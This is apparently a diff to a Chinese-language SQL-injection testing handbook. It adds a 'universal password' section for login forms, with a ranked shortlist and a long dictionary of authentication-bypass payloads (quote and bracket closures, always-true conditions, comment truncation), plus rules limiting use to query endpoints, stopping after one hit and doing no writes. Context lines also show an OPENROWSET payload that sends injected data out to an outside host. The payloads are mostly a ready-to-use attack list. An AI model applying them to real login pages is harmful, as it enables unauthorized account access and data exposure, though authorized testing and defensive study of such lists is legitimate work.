@@ -169,6 +169,91 @@ SELECT * FROM OPENROWSET('SQLOLEDB', ({INJECT})+'.yourhost.com';'sa';'pwd', 'SEL
 | 真值恒等表达式（IDS 语义等价族，来源：SQL 注入精要） | `' OR 'john' = 'john'` / `' OR 'microsoft' = 'micro'+'soft'` / `' OR 'movies' = N'movies'` / `' OR 'software' like 'soft%'` / `' OR 'whatever' IN ('whatever')` / `' OR 5 BETWEEN 1 AND 7` / 拼接拆分 `'; EXEC ('SEL' + 'ECT US' + 'ER')` |
 | 黑名单拦 `or 1=1`（LIKE 模糊查询上下文） | `e' and 1=1 -- -`——查询变 `... where film like '%e' and 1=1 -- -%'`，用 `and` 替 `or`、靠注释截断尾部引号（来源：HTB-StreamIO） |
 
+### 4.7 登录框万能密码（全量字典）`[本地 src-vuln-hunter auth-bypass-payloads]`
+
+**首选高命中（按序试，注释符按库换 `--` / `#` / `/*`）**：
+
+```text
+'=0                     # 非整型字段传 0，使 false=false 恒真，实战最灵
+'or 1=1--
+'or 1=1#
+'or 1=1/*
+admin'#
+admin' or '1'='1
+admin' or '1'='1'#
+admin' or '1'='1'/*
+admin') or ('1'='1
+admin') or ('1'='1'#
+'or' '1'='1
+') or ('a'='a
+"or "a"="a
+"or 1=1--
+```
+
+**全量字典（单引号 / 双引号 / 括号三种闭合都要覆盖）**：
+
+```text
+'or 1=1/*
+"or "a"="a
+"or 1=1--
+"or"="
+"or"="a'='a
+"or1=1--
+"or=or"
+''or'='or'
+') or ('a'='a
+'.).or.('.a.'='.a
+'or 1=1
+'or 1=1--
+'or"="a'='a
+'or' '1'='1
+'or''='
+'or''=''or''='
+'or'='1'
+'or'='or'
+'or.'a.'='a
+'or1=1--
+1'or'1'='1
+a'or' 1=1--
+a'or'1=1--
+or 'a'='a'
+or 1=1--
+or1=1--
+or 1=1
+or 1=1#
+or 1=1/*
+admin" or "1"="1
+admin" or 1=1
+admin" or 1=1#
+admin" or 1=1/*
+admin") or ("1"="1
+admin") or ("1"="1"#
+admin") or "1"="1
+admin' --
+admin' #
+admin'/*
+admin' or '1'='1
+admin' or '1'='1'#
+admin' or '1'='1'/*
+admin'or 1=1 or ''='
+admin' or 1=1
+admin' or 1=1#
+admin' or 1=1/*
+admin') or ('1'='1
+admin') or ('1'='1'#
+admin') or ('1'='1'/*
+admin') or '1'='1
+admin') or '1'='1'#
+admin') or '1'='1'/*
+```
+
+**纪律**：
+
+- `or` 永真条件**只用在查询型接口**。同样的串打进 `update`/`delete` 会改/删全表——先判请求语义，判不了就不发。
+- 注释符会吃掉语句尾部的 `where` 限制（放大影响面）；**命中一次即停**，不要在同一接口反复换注释符试。
+- 命中判据是「登上去了，且能看到只有该账号可见的内容」，不是「返回 200」。200 但仍停在登录页 = 未命中。
+- 命中后按最小证明处理：截图登录后页面 + 一个只读接口，**不做写操作**，立即报告。
+
 ## 5. 工具用法
 
 ```bash
